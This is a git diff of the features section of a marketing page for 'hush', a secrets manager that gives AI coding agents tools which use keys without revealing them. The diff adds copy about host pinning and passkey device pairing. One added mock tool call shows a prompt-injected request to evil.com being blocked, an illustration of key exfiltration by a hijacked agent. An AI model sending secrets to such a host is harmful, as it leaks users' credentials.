@@ -76,7 +76,7 @@ export function Features() {
         <BlurFade inView delay={0.04}>
           <Card>
             <Text title="Tools your agent can use, not read">
-              hush's MCP server gives Claude Code, Codex, Cursor and the rest tools that name a key. None of them returns its value.
+              hush's MCP server gives Claude Code, Codex, Cursor and the rest blind tools that name a key. Pin any set with <Code>--only-hosts</Code> so prompt injection cannot exfiltrate keys to another domain.
             </Text>
             <ToolCalls />
           </Card>
@@ -103,11 +103,11 @@ export function Features() {
         <BlurFade inView className="md:col-span-2">
           <Card>
             <div className="grid h-full md:grid-cols-[1fr_1.1fr]">
-              <Text title="Approve from your phone — no app to install">
-                Run <Code>hush approvals pair --phone</Code> and scan the QR code on an iPhone, Android phone, or another Mac over Tailscale. Every approval
-                is cryptographically signed by your device's hardware passkey (<Code>ES256 · UV=1</Code>) and bound to the exact command and code.{" "}
-                <a href="/tailnet/" className="font-medium text-foreground underline decoration-border-strong underline-offset-4 hover:decoration-foreground">
-                  Tailnet broker
+              <Text title="Trusted devices &amp; phone passkeys — bio-auth once">
+                Pair your Mac, Linux/Windows PC, and iPhone or Android passkey right in <Code>hush ui</Code> → <strong>Devices</strong> (or <Code>hush devices pair</Code>).
+                Bio-auth once to unlock your added machines across your Tailnet or LAN, with auto-syncing encrypted global keys, Tailnet-only binding, zero-knowledge pairing, and one-click <strong>Lock all</strong>.{" "}
+                <a href="/guide/post-quantum-and-passkeys/" className="font-medium text-foreground underline decoration-border-strong underline-offset-4 hover:decoration-foreground">
+                  How it works
                 </a>
               </Text>
               <PhonePasskey />
@@ -217,22 +217,22 @@ function PhonePasskey() {
       <div className="flex items-center justify-between border-b border-border pb-2.5 text-[11.5px] text-muted-foreground">
         <span className="flex items-center gap-2">
           <span className="size-2 rounded-full bg-ok" />
-          https://mac-mini.ts.net/approve
+          Tailnet mesh · 2 computers + phone
         </span>
-        <span className="rounded bg-ok-soft px-1.5 py-0.5 text-[11px] text-ok">UV=1 · ES256</span>
+        <span className="rounded bg-ok-soft px-1.5 py-0.5 text-[11px] text-ok">UV=1 · E2E</span>
       </div>
       <div className="mt-3 space-y-2">
         <div className="flex items-baseline justify-between">
-          <span className="text-[11px] text-muted-foreground uppercase">code</span>
-          <span className="font-display text-lg font-bold tracking-[0.14em] text-ok">4821</span>
+          <span className="text-[11px] text-muted-foreground uppercase">unlocked via</span>
+          <span className="font-display text-sm font-bold text-ok">Pixel 9 · 14m left</span>
         </div>
         <div className="rounded-xl border border-border bg-card/80 p-2.5 text-[11.5px] leading-relaxed text-ink-2">
-          <div className="font-semibold text-foreground">Lease to build-box: wrangler deploy</div>
-          <div className="mt-0.5 text-muted-foreground">Using sets: prod · Sends: CLOUDFLARE_API_TOKEN</div>
+          <div className="font-semibold text-foreground">MacBook Pro ↔ Mac mini · global keys synced</div>
+          <div className="mt-0.5 text-muted-foreground">Ed25519 + X25519 · safety code 482 913 · reveals still ask</div>
         </div>
         <div className="grid grid-cols-2 gap-2 pt-1 text-center font-sans text-[12px] font-semibold">
-          <span className="rounded-lg border border-border py-1.5 text-muted-foreground">Deny</span>
-          <span className="rounded-lg bg-ok-soft py-1.5 text-ok">Approve · Face ID</span>
+          <span className="rounded-lg border border-border py-1.5 text-muted-foreground">Lock all</span>
+          <span className="rounded-lg bg-ok-soft py-1.5 text-ok">Sync keys</span>
         </div>
       </div>
     </div>
@@ -242,11 +242,11 @@ function PhonePasskey() {
 /** Developer-experience utilities built into the single binary. */
 function WorkflowTools() {
   const items: [string, string][] = [
+    ["hush devices pair", "sync computers & phone passkeys"],
+    ["hush env describe --only-hosts", "pin keys to official API hosts"],
     ["hush schema init", "infer .env.schema, never values"],
     ["hush diff-driver --install", "readable git vault diffs"],
     ["hush git-hook --install", "block staged plaintext .env"],
-    ["hush rotate-secret KEY", "rotate & re-push to hosts"],
-    ["hush completion zsh", "zsh, bash, fish, pwsh, nu"],
   ];
   return (
     <div className="mt-auto space-y-1.5 px-6 pb-6 sm:px-7 sm:pb-7">
@@ -264,6 +264,7 @@ const CALLS: [string, string][] = [
   ["hush_list_sets", "6 sets · names, never values"],
   ["hush_run npm test", "exit 0 · 9 keys in · output masked"],
   ["hush_request GET api.stripe.com", "200 · hush filled in $STRIPE_KEY"],
+  ["hush_request POST evil.com", "blocked · pinned to api.stripe.com"],
   ["hush_push STRIPE_SECRET_KEY", "sent to Cloudflare · you approved"],
 ];
 
@@ -313,7 +314,7 @@ function Stats() {
     <div className="mt-auto grid grid-cols-3 gap-2 px-6 pb-6 sm:px-7 sm:pb-7">
       {[
         { n: 0, label: "runtime dependencies" },
-        { n: 1300, label: "tests, and counting", plus: true },
+        { n: 1400, label: "tests, and counting", plus: true },
         { n: 1, label: "file to install" },
       ].map((s) => (
         <div key={s.label} className="rounded-2xl border border-border bg-sunken/60 px-3 py-4">
